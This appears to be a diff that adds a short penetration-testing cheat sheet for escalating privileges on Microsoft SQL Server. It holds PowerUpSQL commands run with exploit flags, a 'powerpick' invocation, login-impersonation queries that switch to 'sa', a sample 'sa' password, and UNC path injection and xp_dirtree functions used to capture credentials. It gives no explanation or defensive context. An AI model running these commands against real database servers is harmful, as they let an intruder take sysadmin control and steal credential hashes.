@@ -1,0 +1,16 @@
+SQL> select is_member('db_owner');
+SQL> execute as user = 'dbo'
+SQL> SELECT is_srvrolemember('sysadmin')
+Invoke-SQLAuditPrivImpersonateLogin -Username sa -Password Password1234 -Instance "<DBSERVERNAME\DBInstance>" -Exploit -Verbose
+powerpick Get-SQLQuery -Instance "<DBSERVERNAME\DBInstance>" -Query "EXECUTE AS LOGIN = 'sa'; SELECT IS_SRVROLEMEMBER(''sysadmin'')" -Verbose -Debug
+SELECT SYSTEM_USER
+SELECT IS_SRVROLEMEMBER('sysadmin')
+EXECUTE AS LOGIN = 'adminuser'
+SELECT ORIGINAL_LOGIN()
+EXECUTE AS LOGIN = 'stduser'
+EXECUTE AS LOGIN = 'sa'
+Invoke-SQLAuditPrivTrustworthy -Instance "<DBSERVERNAME\DBInstance>" -Exploit -Verbose
+SELECT name as database_name, SUSER_NAME(owner_sid) AS database_owner, is_trustworthy_on AS TRUSTWORTHY from sys.databases
+Invoke-SQLAuditPrivXpDirtree
+Invoke-SQLUncPathInjection
+Invoke-SQLAuditPrivXpFileexist
